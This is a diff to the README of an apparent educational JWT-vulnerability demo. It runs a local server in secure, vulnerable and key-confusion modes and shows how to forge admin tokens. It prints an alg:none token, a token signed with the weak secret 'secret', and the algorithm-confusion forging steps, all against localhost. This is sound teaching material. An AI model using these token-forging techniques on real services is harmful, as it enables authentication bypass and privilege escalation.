@@ -17,21 +17,37 @@ env MODE=vulnerable DEMO_PASSWORD=demo ADMIN_PASSWORD=admin-pass ADDR=:8081 go r
 env MODE=confusion DEMO_PASSWORD=demo ADMIN_PASSWORD=admin-pass ADDR=:8082 go run ./cmd/server
 ```
 
+## Where the forged tokens come from
+
+| Forged token | Source | Why it works |
+| --- | --- | --- |
+| `alg: none` admin token | Static unsigned token written in the browser console snippet | Vulnerable mode trusts `alg: none` and skips signature checking |
+| Weak-secret admin token | Precomputed HS256 token signed with the known secret `secret` | Vulnerable mode uses a weak secret and ignores expiration |
+| Confusion admin token | Generated at runtime by `forge_confusion.py` using `/api/pubkey` | Verifier trusts `alg: HS256` and uses the RSA public key PEM as the HMAC secret |
+
+None of these forged tokens come from `/api/login`. The login endpoint returns
+the server's normal token for the authenticated user.
+
 ## Demo 1: Vulnerable mode (`alg: none` + weak secret)
 
-Open `http://localhost:8081`, log in as `student` / `demo`, then open the browser console and run:
+Open `http://localhost:8081`, log in as `student` / `demo`, then open the browser
+console and run:
 
 ```js
 token = "eyJhbGciOiJub25lIiwidHlwIjoiSldUIn0.eyJ1c2VybmFtZSI6InN0dWRlbnQiLCJyb2xlIjoiYWRtaW4ifQ.";
 document.getElementById("profileBtn").click();
 ```
 
+This token is manually crafted in the snippet: header `{"alg":"none","typ":"JWT"}`,
+payload `{"username":"student","role":"admin"}`, and an empty signature. It is
+not returned by the server.
+
 - **Get profile** → `{"username":"student","role":"admin"}`
 - **Admin panel** → `200 {"message":"admin panel","username":"student"}`
 
 The same forged token on secure mode (`http://localhost:8080`) returns `401`.
 
-Weak-secret token (signed with `secret`, expired):
+Weak-secret token (precomputed by signing the same header/payload with HMAC-SHA256 using the known secret `secret`, with an expired `exp`):
 
 ```text
 eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1c2VybmFtZSI6InN0dWRlbnQiLCJyb2xlIjoiYWRtaW4ifQ.vL3Wqrg8L7-IxHOUB2pmhhpvBP1sDyM2yhcgdOWiHZs
@@ -44,6 +60,9 @@ public key at `/api/pubkey`. The vulnerable verifier trusts the token's `alg`
 header and, for `HS256`, uses the RSA public key bytes as the HMAC secret.
 
 ### Step 1: Log in as a normal user
+
+This shows the starting point: the server returns a normal `RS256` token with
+`role: user`. It is **not** the forged token used later.
 
 ```fish
 curl -s -XPOST localhost:8082/api/login -H 'Content-Type: application/json' -d '{"username":"student","password":"demo"}'
@@ -69,6 +88,10 @@ curl -s localhost:8082/api/pubkey -o public.pem
 
 ### Step 3: Forge an `admin` token using only the public key
 
+The server generates a fresh RSA keypair on each start, so the forged token
+cannot be hardcoded. `forge_confusion.py` creates it at runtime from
+`public.pem`:
+
 Fish:
 
 ```fish
@@ -81,8 +104,19 @@ Bash / zsh:
 FORGED=$(python3 forge_confusion.py public.pem)
 ```
 
-The script uses only Python's standard library. Optional arguments override the
-defaults (`student`, `admin`):
+The script builds a new token locally (it does not call `/api/login`):
+
+```text
+header  = base64url({"alg":"HS256","typ":"JWT"})
+payload = base64url({"username":"student","role":"admin"})
+input   = header + "." + payload
+sig     = base64url(HMAC-SHA256(key=public.pem bytes, message=input))
+print(input + "." + sig)
+```
+
+The printed token is captured in `FORGED`. The script uses only Python's
+standard library. Optional arguments override the defaults (`student`,
+`admin`):
 
 ```fish
 python3 forge_confusion.py public.pem <username> <role>
